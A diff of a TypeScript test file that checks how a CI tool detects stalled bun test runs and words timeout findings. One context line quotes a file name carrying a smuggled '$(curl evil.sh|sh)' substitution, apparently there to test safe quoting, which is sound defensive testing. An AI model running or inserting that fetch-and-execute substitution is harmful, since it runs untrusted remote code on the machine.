@@ -135,6 +135,17 @@ describe('stalledRun · a parallel run', () => {
     expect(stalledRun({ command: PARALLEL, output, gateStops })?.stuck).toEqual([a, b, d]);
   });
 
+  test('one that selects by a filter is read by the same stops, never by its last header', () => {
+    // The last header is of a file that had finished; the other worker's hung before it printed one.
+    const [a = '', b = '', c = ''] = FILES;
+    const run = {
+      command: ['bun', 'test', '--parallel=2', '.test.'],
+      output: `${printed(a, b)}\n${crash(c)}`,
+    };
+    expect(stalledRun({ ...run, gateStops: [c] })?.stuck).toEqual([c]);
+    expect(stalledRun(run)?.stuck).toEqual([]);
+  });
+
   test('only the gate’s own stops are named: an earlier SIGKILL is the run’s own crash', () => {
     const [a = '', b = '', c = '', d = ''] = FILES;
     // An OOM kill of c's worker before the deadline, then the gate stopping the two still running.
@@ -174,6 +185,17 @@ describe('stalledRun · a serial run', () => {
       output: 'app/a.live.test.ts:\n(fail) drops a row [5000ms]',
     });
     expect(run?.stuck).toEqual([]);
+    // Nor one with a summary behind it, the run's own or a test's, or right below a line of bun's.
+    const over =
+      'app/a.live.test.ts:\n(pass) one [1ms]\napp/b.live.test.ts:\nRan 1 test across 1 file.';
+    const command = ['bun', 'test', '.live.test.'];
+    expect(stalledRun({ command, output: over })?.stuck).toEqual([]);
+    expect(stalledRun({ command, output: over.replace(/Ran.*/, '') })?.stuck).toEqual([
+      'app/a.live.test.ts',
+    ]);
+    // It prints the name of a file that writes a text as well, and that one may have finished.
+    const text = 'app/a.live.test.ts:\nlistening on 3000';
+    expect(stalledRun({ command, output: text })?.stuck).toEqual([]);
   });
 
   test('anything that is not a settled `bun test` is not read', () => {
@@ -265,7 +287,7 @@ describe('stepTimeoutFinding', () => {
     expect(finding.fix).toStartWith("bun test './src/$(curl evil.sh|sh).test.ts'   # ");
   });
 
-  test('no file named: the run itself did not exit, and the step is the reproduction', () => {
+  test('no file named: that is all that is said, and the step is the reproduction', () => {
     const finding = stepTimeoutFinding(
       'unit',
       { ms: 480_000, declaredMs: 480_000 },
@@ -273,7 +295,7 @@ describe('stepTimeoutFinding', () => {
       'x verify',
     );
     expect(finding.cause).toEndWith(
-      '; its running "bun test --parallel=3 --update-timings" named no file still in flight, so the run itself did not exit',
+      '; its running "bun test --parallel=3 --update-timings" named no file still in flight',
     );
     expect(finding.fix).toStartWith('x verify --only unit --json   # reproduce it alone');
     expect(finding.at).toBeUndefined();
@@ -372,10 +394,7 @@ describe('stepTimeoutFinding', () => {
       },
       'x verify',
     );
-    expect(finding.cause).toContain(
-      'named no file still in flight, so the run itself did not exit',
-    );
-    expect(finding.cause).toContain('after 400 s');
+    expect(finding.cause).toEndWith('named no file still in flight after 400 s');
     expect(finding.fix).toStartWith('x verify --only unit --json   # reproduce it alone');
   });
 
